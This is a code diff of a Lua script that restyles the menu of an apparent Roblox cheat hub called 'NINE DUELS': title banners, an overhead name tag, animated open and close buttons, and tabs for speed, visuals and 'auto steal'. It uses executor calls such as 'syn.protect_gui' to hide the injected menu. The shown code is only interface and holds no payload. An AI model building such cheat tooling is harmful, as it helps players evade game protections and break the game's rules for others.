+    pcall(function() if syn and syn.protect_gui then syn.protect_gui(gui) end end)
+    local ok = pcall(function() gui.Parent = CoreGui end)
+    if not ok then gui.Parent = pgui end
+    -- El título se muestra sobre la cabeza del personaje, no fijo en la pantalla.
+    local titleEmbed = Instance.new("Frame")
+    titleEmbed.Name = "TitleEmbed"
+    titleEmbed.Parent = gui
+    titleEmbed.Size = UDim2.new(0, 280, 0, 54)
+    titleEmbed.Position = UDim2.new(0.5, -140, 0, 55)
+    titleEmbed.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+    titleEmbed.BackgroundTransparency = 0.15
+    titleEmbed.BorderSizePixel = 0
+    titleEmbed.ZIndex = 50
+    titleEmbed.Visible = false
+    Instance.new("UICorner", titleEmbed).CornerRadius = UDim.new(0, 14)
+    -- Borde blanco brillante
+    local titleStroke = Instance.new("UIStroke")
+    titleStroke.Parent = titleEmbed
+    titleStroke.Color = Color3.fromRGB(255, 255, 255)
+    titleStroke.Thickness = 2
+    titleStroke.Transparency = 0.3
+    -- Degradado lateral para efecto llamativo
+    local titleGrad = Instance.new("UIGradient")
+    titleGrad.Parent = titleEmbed
+    titleGrad.Rotation = 90
+    titleGrad.Color = ColorSequence.new({
+        ColorSequenceKeypoint.new(0,  Color3.fromRGB(30, 30, 30)),
+        ColorSequenceKeypoint.new(0.5, Color3.fromRGB(10, 10, 10)),
+        ColorSequenceKeypoint.new(1,  Color3.fromRGB(30, 30, 30)),
+    })
+    -- Texto del título
+    local screenTitle = Instance.new("TextLabel")
+    screenTitle.Name = "ScreenTitle"
+    screenTitle.Parent = titleEmbed
+    screenTitle.Size = UDim2.new(1, -16, 1, 0)
+    screenTitle.Position = UDim2.new(0, 8, 0, 0)
+    screenTitle.BackgroundTransparency = 1
+    screenTitle.Text = "NINE DUELS"
+    screenTitle.TextColor3 = Color3.fromRGB(235, 248, 255)
+    screenTitle.TextTransparency = 0
+    screenTitle.Font = Enum.Font.GothamBlack
+    screenTitle.TextSize = 32
+    screenTitle.TextXAlignment = Enum.TextXAlignment.Center
+    screenTitle.TextYAlignment = Enum.TextYAlignment.Center
+    screenTitle.TextStrokeColor3 = Color3.fromRGB(40, 140, 255)
+    screenTitle.TextStrokeTransparency = 0.7
+    screenTitle.ZIndex = 51
+    -- Línea decorativa inferior
+    local titleLine = Instance.new("Frame")
+    titleLine.Parent = titleEmbed
+    titleLine.Size = UDim2.new(0.7, 0, 0, 2)
+    titleLine.Position = UDim2.new(0.15, 0, 1, -3)
+    titleLine.BackgroundColor3 = Color3.fromRGB(50, 160, 255)
+    titleLine.BackgroundTransparency = 0.4
+    titleLine.BorderSizePixel = 0
+    titleLine.ZIndex = 52
+    Instance.new("UICorner", titleLine).CornerRadius = UDim.new(1, 0)
+    local lineGrad = Instance.new("UIGradient")
+    lineGrad.Parent = titleLine
+    lineGrad.Transparency = NumberSequence.new({
         NumberSequenceKeypoint.new(0, 1),
-        NumberSequenceKeypoint.new(0.2, 0.15),
-        NumberSequenceKeypoint.new(0.8, 0.15),
+        NumberSequenceKeypoint.new(0.5, 0),
         NumberSequenceKeypoint.new(1, 1),
     })
 
-    mainUIScale = Instance.new("UIScale", main)
-    mainUIScale.Scale = uiScaleValue / 100
-
-    local closeBtn = Instance.new("ImageButton", main)
-    closeBtn.Name = "CloseBtn"
-    closeBtn.Size = UDim2.new(0, 34, 0, 34)
-    closeBtn.Position = UDim2.new(1, -44, 0, 8)
-    closeBtn.BackgroundTransparency = 1
-    closeBtn.Image = "rbxassetid://85880772656434"
-    closeBtn.ScaleType = Enum.ScaleType.Fit
-    closeBtn.AutoButtonColor = false
-    closeBtn.ZIndex = 200
-    local closeScale = Instance.new("UIScale", closeBtn)
-    hubConnect(closeBtn.MouseEnter, function()
-        TS:Create(closeScale, TweenInfo.new(0.12, Enum.EasingStyle.Quad), {Scale = 1.1}):Play()
-    end)
-    hubConnect(closeBtn.MouseLeave, function()
-        TS:Create(closeScale, TweenInfo.new(0.12, Enum.EasingStyle.Quad), {Scale = 1}):Play()
-    end)
-    hubConnect(closeBtn.InputBegan, function(input)
-        if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
-            TS:Create(closeScale, TweenInfo.new(0.08), {Scale = 0.9}):Play()
-        end
-    end)
-    hubConnect(closeBtn.InputEnded, function(input)
-        if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
-            TS:Create(closeScale, TweenInfo.new(0.1), {Scale = 1}):Play()
-        end
-    end)
-
-    miniBtn = Instance.new("ImageButton", gui)
-    miniBtn.Name = "MinimizedFrame"
-    miniBtn.Size = UDim2.new(0, 56, 0, 56)
-    miniBtn.Position = UDim2.new(0, 18, 0, 60)
-    miniBtn.BackgroundTransparency = 1
-    miniBtn.Image = "rbxassetid://88742213979477"
-    miniBtn.ScaleType = Enum.ScaleType.Fit
-    miniBtn.AutoButtonColor = false
-    miniBtn.ZIndex = 20
-    miniBtn.Visible = false
-
-    local miniUIScale = Instance.new("UIScale", miniBtn)
-
-    hubConnect(miniBtn.MouseEnter, function()
-        TS:Create(miniUIScale, TweenInfo.new(0.14, Enum.EasingStyle.Quad), {Scale = 1.08}):Play()
-    end)
-    hubConnect(miniBtn.MouseLeave, function()
-        TS:Create(miniUIScale, TweenInfo.new(0.16, Enum.EasingStyle.Quad), {Scale = 1}):Play()
-    end)
-    hubConnect(miniBtn.InputBegan, function(input)
-        if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
-            TS:Create(miniUIScale, TweenInfo.new(0.08), {Scale = 0.92}):Play()
-        end
-    end)
-    hubConnect(miniBtn.InputEnded, function(input)
-        if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
-            TS:Create(miniUIScale, TweenInfo.new(0.12), {Scale = 1}):Play()
-        end
-    end)
-
-    mainOriginalPosition = main.Position
-    hubConnect(main:GetPropertyChangedSignal("Position"), function()
-        mainOriginalPosition = main.Position
-    end)
-
-    showGui = function()
-        if not main then return end
-        main.Visible = true
-        miniBtn.Visible = false
-        main.BackgroundTransparency = 1
-        TS:Create(main, TweenInfo.new(0.22, Enum.EasingStyle.Quad, Enum.EasingDirection.Out), {BackgroundTransparency = 0}):Play()
-    end
-
-    hideGui = function()
-        if not main or not main.Visible then return end
-        TS:Create(main, TweenInfo.new(0.18, Enum.EasingStyle.Quad, Enum.EasingDirection.In), {BackgroundTransparency = 1}):Play()
-        task.delay(0.18, function()
-            if main then main.Visible = false end
-            if miniBtn then miniBtn.Visible = true end
+    -- Título pequeño sobre la cabeza del jugador.
+    local function attachOverheadTitle(character)
+        if not character then return end
+        task.spawn(function()
+            local head = character:WaitForChild("Head", 8)
+            if not head or not head.Parent then return end
+            local old = head:FindFirstChild("NineDuelsOverheadTitle")
+            if old then old:Destroy() end
+            local billboard = Instance.new("BillboardGui")
+            billboard.Name = "NineDuelsOverheadTitle"
+            billboard.Adornee = head
+            billboard.AlwaysOnTop = true
+            billboard.LightInfluence = 0
+            billboard.Size = UDim2.fromOffset(150, 26)
+            billboard.StudsOffset = Vector3.new(0, 2.45, 0)
+            billboard.MaxDistance = 180
+            billboard.Parent = head
+            local label = Instance.new("TextLabel")
+            label.Name = "Title"
+            label.Size = UDim2.fromScale(1, 1)
+            label.BackgroundTransparency = 1
+            label.Text = "NINE DUELS"
+            label.TextColor3 = Color3.fromRGB(255, 255, 255)
+            label.TextStrokeColor3 = Color3.fromRGB(0, 0, 0)
+            label.TextStrokeTransparency = 0.25
+            label.Font = Enum.Font.GothamBlack
+            label.TextScaled = true
+            label.Parent = billboard
+            local constraint = Instance.new("UITextSizeConstraint")
+            constraint.MinTextSize = 8
+            constraint.MaxTextSize = 13
+            constraint.Parent = label
         end)
     end
+    if LP.Character then attachOverheadTitle(LP.Character) end
+    LP.CharacterAdded:Connect(attachOverheadTitle)
 
-    hubConnect(closeBtn.MouseButton1Click, hideGui)
-    drag(main, 98, false)
-    hubConnect(miniBtn.MouseButton1Click, showGui)
+    main = MVPUI.new("Frame", gui, {Name = "Main", Size = UDim2.fromOffset(GUI_W, GUI_H),
+        Position = UDim2.new(0.5, -124, 0.5, -170), BackgroundColor3 = PANEL_BG,
+        BorderSizePixel = 0, ClipsDescendants = true, Active = true})
+    MVPUI.round(main, 18)
+    local border = MVPUI.stroke(main, ACCENT_GLOW, 0.15, 2.2)
+    border.Name = "MainBorder"
+    -- Soft outer glow ring
+    local glowRing = MVPUI.new("Frame", main, {Name = "GlowRing", BackgroundTransparency = 1,
+        Size = UDim2.new(1, 10, 1, 10), Position = UDim2.fromOffset(-5, -5), ZIndex = 0})
+    MVPUI.round(glowRing, 22)
+    local glowStroke = MVPUI.stroke(glowRing, ACCENT, 0.72, 4)
+    glowStroke.Name = "GlowStroke"
+    mainUIScale = MVPUI.new("UIScale", main, {Scale = uiScaleValue / 100})
+    local bg = MVPUI.new("ImageLabel", main, {Name = "BackgroundImage", Size = UDim2.fromScale(1, 1),
+        Image = "rbxassetid://" .. backgroundImages[backgroundIndex], ImageTransparency = backgroundImageTransparency,
+        BackgroundTransparency = 1, ScaleType = Enum.ScaleType.Crop, ZIndex = 1, Visible = backgroundMode ~= "None"})
+    MVPUI.round(bg, 18)
+    local veil = MVPUI.new("Frame", main, {Name = "BackgroundVeil", Size = UDim2.fromScale(1, 1),
+        BackgroundColor3 = Color3.fromRGB(6, 18, 40), BackgroundTransparency = 0.72, BorderSizePixel = 0, ZIndex = 1, Visible = backgroundMode ~= "None"})
+    MVPUI.new("UIGradient", veil, {Rotation = 35, Transparency = NumberSequence.new({
+        NumberSequenceKeypoint.new(0, 0.38), NumberSequenceKeypoint.new(0.6, 0.52), NumberSequenceKeypoint.new(1, 0.38)})})
+    MVPUI.round(veil, 18)
+    local innerBorder = MVPUI.new("Frame", main, {Name = "PanelInset", Position = UDim2.fromOffset(3, 3),
+        Size = UDim2.new(1, -6, 1, -6), BackgroundTransparency = 1, BorderSizePixel = 0, ZIndex = 3})
+    MVPUI.round(innerBorder, 15)
+    MVPUI.stroke(innerBorder, Color3.fromRGB(180, 180, 190), 0.93, 1)
+    local topLight = MVPUI.new("Frame", main, {Name = "TopLight", Position = UDim2.fromOffset(28, 1),
+        Size = UDim2.new(1, -56, 0, 2), BackgroundColor3 = ACCENT_GLOW, BorderSizePixel = 0, ZIndex = 4})
+    MVPUI.new("UIGradient", topLight, {Transparency = NumberSequence.new({
+        NumberSequenceKeypoint.new(0, 1), NumberSequenceKeypoint.new(0.5, 0.25), NumberSequenceKeypoint.new(1, 1)})})
+    local header = MVPUI.new("Frame", main, {Name = "ScriptHeader", Position = UDim2.fromOffset(14, 6),
+        Size = UDim2.new(1, -28, 0, 72), BackgroundColor3 = Color3.fromRGB(20, 20, 24),
+        BorderSizePixel = 0, ClipsDescendants = true, ZIndex = 5})
+    MVPUI.round(header, 15)
+    MVPUI.stroke(header, Color3.fromRGB(140, 140, 150), 0.65, 1)
+    MVPUI.art = MVPUI.new("ImageLabel", header, {Name = "Scene", Size = UDim2.fromScale(1, 1),
+        Image = bg.Image, ImageTransparency = 0.22, BackgroundTransparency = 1, ScaleType = Enum.ScaleType.Crop, ZIndex = 5})
+    local shade = MVPUI.new("Frame", header, {Name = "ArtworkShade", Size = UDim2.fromScale(1, 1), BorderSizePixel = 0,
+        BackgroundColor3 = Color3.fromRGB(8, 8, 10), BackgroundTransparency = 0.1, ZIndex = 6})
+    MVPUI.new("UIGradient", shade, {Rotation = 0, Transparency = NumberSequence.new({
+        NumberSequenceKeypoint.new(0, 0.02), NumberSequenceKeypoint.new(0.52, 0.2), NumberSequenceKeypoint.new(1, 0.7)})})
+    local badge = MVPUI.new("Frame", header, {Name = "Edition", Position = UDim2.fromOffset(13, 5),
+        Size = UDim2.fromOffset(97, 17), BackgroundColor3 = Color3.fromRGB(40, 40, 46),
+        BackgroundTransparency = 0.12, BorderSizePixel = 0, ZIndex = 7})
+    MVPUI.round(badge, 5)
+    local edition = MVPUI.text(badge, "DUELS", UDim2.fromOffset(7, 0), UDim2.new(1, -14, 1, 0), 8,
+        Color3.fromRGB(100, 180, 255), 8)
+    edition.Font = Enum.Font.GothamBold
+    scriptLogoRef = MVPUI.text(header, "NINE", UDim2.fromOffset(11, 14), UDim2.fromOffset(175, 42), 36, WHITE, 8)
+    scriptLogoRef.Font = Enum.Font.GothamBlack
+    MVPUI.titleGradient = MVPUI.new("UIGradient", scriptLogoRef, {Rotation = 90,
+        Color = ColorSequence.new(Color3.fromRGB(40, 150, 255), Color3.fromRGB(160, 210, 255))})
+    pcall(function() applyRivalTitleTheme("Blue") end)
+    local nightLbl = MVPUI.text(header, "DUELS", UDim2.fromOffset(14, 54), UDim2.fromOffset(180, 16), 11,
+        ACCENT_GLOW, 8)
+    nightLbl.Font = Enum.Font.GothamBold
+    local glow = MVPUI.new("Frame", header, {Name = "PumpkinGlow", AnchorPoint = Vector2.new(0.5, 0.5),
+        Position = UDim2.new(1, -56, 0.54, 0), Size = UDim2.fromOffset(64, 64),
+        BackgroundColor3 = getThemeColor(), BackgroundTransparency = 0.91, BorderSizePixel = 0, ZIndex = 7})
+    MVPUI.round(glow, 50)
+    local ring = MVPUI.new("Frame", header, {Name = "PumpkinRing", AnchorPoint = Vector2.new(0.5, 0.5),
+        Position = glow.Position, Size = UDim2.fromOffset(58, 58), BackgroundTransparency = 1, ZIndex = 7})
+    MVPUI.round(ring, 50)
+    MVPUI.stroke(ring, Color3.fromRGB(255, 202, 127), 0.63, 1)
+    local pumpkin = MVPUI.pumpkin(header, UDim2.new(1, -82, 0.54, -26), 52, 8)
+    table.insert(MVPUI.animated, {object = pumpkin, position = pumpkin.Position, y = 2.5, rotate = 2})
+    for i = 1, 4 do
+        local ember = MVPUI.new("Frame", header, {Name = "Ember", Size = UDim2.fromOffset(2, 2),
+            Position = UDim2.new(0.58 + i * 0.07, 0, 0.14 + (i % 3) * 0.25, 0),
+            BackgroundColor3 = Color3.fromRGB(200, 200, 210), BackgroundTransparency = 0.5,
+            BorderSizePixel = 0, ZIndex = 8})
+        table.insert(MVPUI.animated, {object = ember, position = ember.Position, x = 2, y = 4})
+    end
+    bg.Visible = false
+    veil.Visible = false
+    innerBorder.Visible = false
+    topLight.Visible = false
+    header.Visible = false
 
-    local tabContent = Instance.new("Frame", main)
-    tabContent.Size = UDim2.new(1, 0, 1, -(HEADER_H + 8))
-    tabContent.Position = UDim2.new(0, 0, 0, HEADER_H + 4)
-    tabContent.BackgroundTransparency = 1
-    tabContent.ClipsDescendants = true
-    tabContent.ZIndex = 5
 
-    local mainPage = Instance.new("ScrollingFrame", tabContent)
-    mainPage.Size = UDim2.new(1, 0, 1, 0)
-    mainPage.Position = UDim2.new(0, 0, 0, 0)
-    mainPage.BackgroundTransparency = 1
-    mainPage.BorderSizePixel = 0
-    mainPage.ClipsDescendants = true
-    mainPage.ScrollBarThickness = 0
-    mainPage.ScrollBarImageColor3 = getThemeColor()
-    mainPage.ScrollBarImageTransparency = 1
-    mainPage.CanvasSize = UDim2.new(0, 0, 0, 0)
-    mainPage.AutomaticCanvasSize = Enum.AutomaticSize.Y
-    mainPage.ScrollingDirection = Enum.ScrollingDirection.Y
-    mainPage.ElasticBehavior = Enum.ElasticBehavior.Never
-    mainPage.ZIndex = 6
+    local close = MVPUI.new("TextButton", main, {Name = "Close", Size = UDim2.fromOffset(26, 26),
+        Position = UDim2.new(1, -34, 0, 7), Text = "−", TextSize = 20, Font = Enum.Font.GothamMedium,
+        TextColor3 = WHITE, BackgroundColor3 = INP, BackgroundTransparency = 0.06,
+        BorderSizePixel = 0, AutoButtonColor = false, ZIndex = 21})
+    MVPUI.round(close, 10)
+    MVPUI.stroke(close, ACCENT, 0.35, 1.4)
+    miniBtn = MVPUI.new("TextButton", gui, {Name = "MinimizedFrame", Size = UDim2.fromOffset(188, 40),
+        Position = UDim2.fromOffset(16, 58), Text = "NINE DUELS", BackgroundColor3 = Color3.fromRGB(10, 28, 58),
+        BorderSizePixel = 0, AutoButtonColor = false, Visible = false, ZIndex = 25, ClipsDescendants = true})
+    MVPUI.round(miniBtn, 12)
+    local miniStroke = MVPUI.stroke(miniBtn, ACCENT_GLOW, 0.08, 2)
+    miniStroke.Name = "MenuStroke"
+    miniBtn.TextColor3 = Color3.fromRGB(230, 245, 255)
+    miniBtn.Text = "NINE DUELS"
+    miniBtn.TextTransparency = 0
+    miniBtn.Font = Enum.Font.GothamBlack
+    miniBtn.TextSize = 13
+    local miniGrad = Instance.new("UIGradient")
+    miniGrad.Color = ColorSequence.new(Color3.fromRGB(30, 90, 200), Color3.fromRGB(10, 28, 58))
+    miniGrad.Rotation = 90
+    miniGrad.Parent = miniBtn
+    miniBtn.TextXAlignment = Enum.TextXAlignment.Center
+    miniBtn.TextYAlignment = Enum.TextYAlignment.Center
+    -- Solid black rectangular menu button with a gray outline.
+    local miniShine = Instance.new("Frame")
+    miniShine.Name = "MenuShine"
+    miniShine.Size = UDim2.new(0.45, 0, 1.25, 0)
+    miniShine.Position = UDim2.new(-0.5, 0, -0.2, 0)
+    miniShine.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+    miniShine.BackgroundTransparency = 0.82
+    miniShine.BorderSizePixel = 0
+    miniShine.ZIndex = 26
+    miniShine.Rotation = 18
+    miniShine.Parent = miniBtn
+    MVPUI.round(miniShine, 8)
+    local miniScale = Instance.new("UIScale")
+    miniScale.Name = "MenuScale"
+    miniScale.Scale = 1
+    miniScale.Parent = miniBtn
+    task.spawn(function()
+        while miniBtn and miniBtn.Parent do
+            if miniBtn.Visible then
+                pcall(function()
+                    TS:Create(miniShine, TweenInfo.new(1.6, Enum.EasingStyle.Sine, Enum.EasingDirection.InOut), {
+                        Position = UDim2.new(1.1, 0, -0.2, 0)
+                    }):Play()
+                end)
+                task.wait(1.7)
+                if miniShine and miniShine.Parent then
+                    miniShine.Position = UDim2.new(-0.5, 0, -0.2, 0)
+                end
+                task.wait(0.9)
+            else
+                task.wait(0.4)
+            end
+        end
+    end)
+    miniBtn.MouseEnter:Connect(function()
+        if not miniBtn or not miniBtn.Parent then return end
+        pcall(function()
+            TS:Create(miniScale, TweenInfo.new(0.18, Enum.EasingStyle.Back, Enum.EasingDirection.Out), {Scale = 1.08}):Play()
+            if miniStroke then
+                TS:Create(miniStroke, TweenInfo.new(0.18), {Color = Color3.fromRGB(230, 230, 240), Transparency = 0.05}):Play()
+            end
+        end)
+    end)
+    miniBtn.MouseLeave:Connect(function()
+        if not miniBtn or not miniBtn.Parent then return end
+        pcall(function()
+            TS:Create(miniScale, TweenInfo.new(0.18, Enum.EasingStyle.Quad, Enum.EasingDirection.Out), {Scale = 1}):Play()
+            if miniStroke then
+                TS:Create(miniStroke, TweenInfo.new(0.18), {Color = Color3.fromRGB(170, 170, 180), Transparency = 0.15}):Play()
+            end
+        end)
+    end)
+    miniBtn.MouseButton1Down:Connect(function()
+        if miniScale then pcall(function() TS:Create(miniScale, TweenInfo.new(0.08), {Scale = 0.94}):Play() end) end
+    end)
+    miniBtn.MouseButton1Up:Connect(function()
+        if miniScale then pcall(function() TS:Create(miniScale, TweenInfo.new(0.12, Enum.EasingStyle.Back), {Scale = 1.05}):Play() end) end
+    end)
+    -- The compact Or-style MENU button intentionally has no MVP artwork.
+    local miniTitle = MVPUI.text(miniBtn, "MVP", UDim2.fromOffset(50, 7), UDim2.fromOffset(62, 18), 15, WHITE, 28)
+    miniTitle.Visible = false
+    miniTitle.Font = Enum.Font.GothamBlack
+    local miniSub = MVPUI.text(miniBtn, "NIGHTFALL", UDim2.fromOffset(50, 26), UDim2.fromOffset(68, 12), 7, getThemeColor(), 28)
+    miniSub.Visible = false
+    local miniArrow = MVPUI.text(miniBtn, "›", UDim2.new(1, -22, 0, 8), UDim2.fromOffset(17, 30), 22, WHITE, 28)
+    miniArrow.Visible = false
+    miniBackgroundImage = nil
+    local animating, animationId, tween = false, 0, nil
+    local function animate(open)
+        animationId = animationId + 1
+        local thisId = animationId
+        if tween then tween:Cancel() end
+        animating = true
+        local width, height = MVPUI.width or GUI_W, MVPUI.height or GUI_H
+        local scaleObj = main:FindFirstChild("OpenCloseScale")
+        if not scaleObj then
+            scaleObj = Instance.new("UIScale")
+            scaleObj.Name = "OpenCloseScale"
+            scaleObj.Parent = main
+        end
+        if open then
+            miniBtn.Visible = false
+            main.Visible = true
+            main.Size = UDim2.fromOffset(width, height)
+            scaleObj.Scale = 0.82
+            main.BackgroundTransparency = 0.35
+            tween = TS:Create(scaleObj, TweenInfo.new(0.32, Enum.EasingStyle.Back, Enum.EasingDirection.Out), {Scale = 1})
+            TS:Create(main, TweenInfo.new(0.28, Enum.EasingStyle.Quad, Enum.EasingDirection.Out), {BackgroundTransparency = 0}):Play()
+            tween.Completed:Connect(function()
+                if thisId ~= animationId or not main.Parent then return end
+                animating = false
+                scaleObj.Scale = 1
+                main.Visible = true
+                miniBtn.Visible = false
+            end)
+            tween:Play()
+        else
+            main.Visible = true
+            tween = TS:Create(scaleObj, TweenInfo.new(0.22, Enum.EasingStyle.Quad, Enum.EasingDirection.In), {Scale = 0.86})
+            TS:Create(main, TweenInfo.new(0.22, Enum.EasingStyle.Quad, Enum.EasingDirection.In), {BackgroundTransparency = 0.4}):Play()
+            tween.Completed:Connect(function()
+                if thisId ~= animationId or not main.Parent then return end
+                animating = false
+                main.Visible = false
+                miniBtn.Visible = true
+                scaleObj.Scale = 1
+                main.BackgroundTransparency = 0
+                main.Size = UDim2.fromOffset(width, height)
+                -- miniBtn appear pulse
+                local ms = miniBtn:FindFirstChild("MenuScale")
+                if ms then
+                    ms.Scale = 0.85
+                    TS:Create(ms, TweenInfo.new(0.25, Enum.EasingStyle.Back, Enum.EasingDirection.Out), {Scale = 1}):Play()
+                end
+            end)
+            tween:Play()
+        end
+    end
+    showGui = function() animate(true) end
+    hideGui = function() animate(false) end
+    close.Activated:Connect(hideGui)
+    miniBtn.Activated:Connect(showGui)
+    _G.__RivalHubMainOriginalPos = main.Position
+    main:GetPropertyChangedSignal("Position"):Connect(function()
+        if not animating then _G.__RivalHubMainOriginalPos = main.Position end
+    end)
+    drag(main, 80)
+    -- Título grande NINE DUELS
+    local bigTitle = Instance.new("TextLabel")
+    bigTitle.Name = "BigTitle"
+    bigTitle.Parent = main
+    bigTitle.Size = UDim2.new(1, 0, 0, 40)
+    bigTitle.Position = UDim2.fromOffset(0, 0)
+    bigTitle.BackgroundTransparency = 1
+    bigTitle.Text = "NINE DUELS"
+    bigTitle.TextColor3 = Color3.fromRGB(230, 245, 255)
+    bigTitle.TextTransparency = 0
+    bigTitle.Font = Enum.Font.GothamBlack
+    bigTitle.TextSize = 15
+    bigTitle.TextXAlignment = Enum.TextXAlignment.Center
+    bigTitle.TextYAlignment = Enum.TextYAlignment.Center
+    bigTitle.TextStrokeColor3 = Color3.fromRGB(0, 0, 0)
+    bigTitle.TextStrokeTransparency = 0.5
+    bigTitle.ZIndex = 20
+    local titleArtwork = Instance.new("ImageLabel")
+    titleArtwork.Name = "NineDuelsTitleArtwork"
+    titleArtwork.Parent = bigTitle
+    titleArtwork.Size = UDim2.new(0.78, 0, 0.9, 0)
+    titleArtwork.Position = UDim2.new(0.11, 0, 0.05, 0)
+    titleArtwork.Visible = false
+    titleArtwork.BackgroundTransparency = 1
+    titleArtwork.Image = "rbxassetid://79188812594921"
+    titleArtwork.ScaleType = Enum.ScaleType.Fit
+    titleArtwork.ZIndex = 21
 
-    local singleLayout = Instance.new("UIListLayout", mainPage)
-    singleLayout.SortOrder = Enum.SortOrder.LayoutOrder
-    singleLayout.Padding = UDim.new(0, 8)
-    singleLayout.HorizontalAlignment = Enum.HorizontalAlignment.Center
-
-    local singlePadding = Instance.new("UIPadding", mainPage)
-    singlePadding.PaddingLeft = UDim.new(0, 8)
-    singlePadding.PaddingRight = UDim.new(0, 8)
-    singlePadding.PaddingTop = UDim.new(0, 6)
-    singlePadding.PaddingBottom = UDim.new(0, 20)
-
+    local tabBar = MVPUI.new("Frame", main, {Name = "Navigation", Size = UDim2.new(0, 58, 1, -74),
+        Position = UDim2.fromOffset(0, 74), BackgroundColor3 = Color3.fromRGB(8, 20, 45),
+        BackgroundTransparency = 0.06, BorderSizePixel = 0, ZIndex = 14})
+    MVPUI.round(tabBar, 6)
+    MVPUI.stroke(tabBar, Color3.fromRGB(15, 15, 15), 0.62, 1)
+    MVPUI.new("UIListLayout", tabBar, {FillDirection = Enum.FillDirection.Vertical,
+        HorizontalAlignment = Enum.HorizontalAlignment.Center, VerticalAlignment = Enum.VerticalAlignment.Top,
+        Padding = UDim.new(0, 6), SortOrder = Enum.SortOrder.LayoutOrder})
+    local headingPanel = MVPUI.new("Frame", main, {Name = "SectionPanel", Visible = false, Position = UDim2.fromOffset(14, 85),
+        Size = UDim2.new(1, -28, 0, 27), BackgroundColor3 = Color3.fromRGB(21, 24, 29),
+        BackgroundTransparency = 0.12, BorderSizePixel = 0, ZIndex = 6})
+    MVPUI.round(headingPanel, 8)
+    MVPUI.stroke(headingPanel, Color3.fromRGB(128, 103, 72), 0.82, 1)
+    local pageHeading = MVPUI.text(main, "01   /   COMBAT", UDim2.fromOffset(25, 87), UDim2.new(1, -50, 0, 23), 11, WHITE, 8)
+    pageHeading.Name = "SectionHeading"
+    pageHeading.Visible = false
+    pageHeading.Font = Enum.Font.Bangers
+    local headingRule = MVPUI.new("Frame", main, {Visible = false, Position = UDim2.fromOffset(20, 114),
+        Size = UDim2.new(1, -44, 0, 1), BackgroundColor3 = ROW_BORDER, BackgroundTransparency = 0.48, BorderSizePixel = 0, ZIndex = 7})
+    local tabContent = MVPUI.new("Frame", main, {Name = "Content", Size = UDim2.new(1, -62, 1, -74),
+        Position = UDim2.fromOffset(62, 74), BackgroundTransparency = 1, ClipsDescendants = true, ZIndex = 6})
+    local footer = MVPUI.new("Frame", main, {Visible = false, Name = "Footer", Position = UDim2.new(0, 14, 1, -34),
+        Size = UDim2.new(1, -28, 0, 25), BackgroundTransparency = 1, ZIndex = 8})
+    MVPUI.new("Frame", footer, {Size = UDim2.new(1, 0, 0, 1), BackgroundColor3 = ROW_BORDER,
+        BackgroundTransparency = 0.62, BorderSizePixel = 0, ZIndex = 8})
+    local avatar = MVPUI.new("ImageLabel", footer, {Position = UDim2.fromOffset(2, 6), Size = UDim2.fromOffset(17, 17),
+        Image = "rbxthumb://type=AvatarHeadShot&id=" .. LP.UserId .. "&w=150&h=150", BackgroundColor3 = INP, BorderSizePixel = 0, ZIndex = 8})
+    MVPUI.round(avatar, 5)
+    MVPUI.text(footer, "@" .. LP.Name, UDim2.fromOffset(27, 5), UDim2.new(0.5, -32, 0, 18), 9, Color3.fromRGB(179, 177, 169), 9)
+    MVPUI.footerStats = MVPUI.text(footer, "MVP  /  NIGHTFALL", UDim2.new(0.5, 0, 0, 5), UDim2.new(0.5, -3, 0, 18), 8,
+        Color3.fromRGB(211, 167, 108), 9)
+    MVPUI.footerStats.TextXAlignment = Enum.TextXAlignment.Right
+    local tabs = {"Speed", "Custom", "Visual", "Settings", "Keybinds"}
+    local titles = {"SPEED", "CUSTOM", "VISUAL", "SETTINGS", "KEYBINDS"}
+    local headings = {"MOVEMENT", "COMBAT", "APPEARANCE", "AUTO STEAL", "KEYBINDS"}
+    tabButtons = {}
+    local contentPages = {}
+    for i, name in ipairs(tabs) do
+        local button = MVPUI.new("TextButton", tabBar, {Name = name, Text = "", Size = UDim2.new(1, 0, 0, 26),
+            BackgroundColor3 = Color3.fromRGB(8, 20, 45), BackgroundTransparency = 1, BorderSizePixel = 0,
+            Font = Enum.Font.GothamBold, TextSize = 11, TextColor3 = WHITE,
+            AutoButtonColor = false, ZIndex = 15, LayoutOrder = i})
+        local stroke = MVPUI.stroke(button, Color3.fromRGB(15, 15, 15), 1, 1)
+        stroke.Name = "TabStroke"
+        local caption = MVPUI.text(button, titles[i], UDim2.fromScale(0, 0), UDim2.fromScale(1, 1), 9, WHITE, 0)
+        caption.Name = "Caption"
+        caption.Font = Enum.Font.GothamBold
+        caption.TextXAlignment = Enum.TextXAlignment.Center
+        local underline = MVPUI.new("Frame", button, {Name = "Underline", Size = UDim2.new(0, 2, 0.55, 0),
+            Position = UDim2.new(1, -2, 0.225, 0), BackgroundColor3 = Color3.fromRGB(230, 230, 235), BorderSizePixel = 0, Visible = i == 1, ZIndex = 16})
+        MVPUI.round(underline, 2)
+        local page = MVPUI.new("ScrollingFrame", tabContent, {Name = name, Size = UDim2.fromScale(1, 1),
+            BackgroundTransparency = 1, BorderSizePixel = 0, ScrollBarThickness = 2, ScrollBarImageColor3 = getThemeColor(),
+            ScrollBarImageTransparency = 0.36, AutomaticCanvasSize = Enum.AutomaticSize.Y, CanvasSize = UDim2.new(),
+            ScrollingDirection = Enum.ScrollingDirection.Y, ClipsDescendants = true, Visible = i == 1, ZIndex = 6})
+        MVPUI.new("UIListLayout", page, {Padding = UDim.new(0, 8), SortOrder = Enum.SortOrder.LayoutOrder,
+            HorizontalAlignment = Enum.HorizontalAlignment.Center})
+        MVPUI.new("UIPadding", page, {PaddingLeft = UDim.new(0, 12), PaddingRight = UDim.new(0, 12),
+            PaddingTop = UDim.new(0, 3), PaddingBottom = UDim.new(0, 18)})
+        contentPages[name] = page
+        table.insert(tabButtons, button)
+        local function select()
+            pageHeading.Text = string.format("%02d   /   %s", i, headings[i])
+            for _, p in pairs(contentPages) do p.Visible = false end
+            page.Visible = true
+            page.Position = UDim2.fromOffset(MVPUI.effects and 8 or 0, 0)
+            TS:Create(page, TweenInfo.new(0.18), {Position = UDim2.fromOffset(0, 0)}):Play()
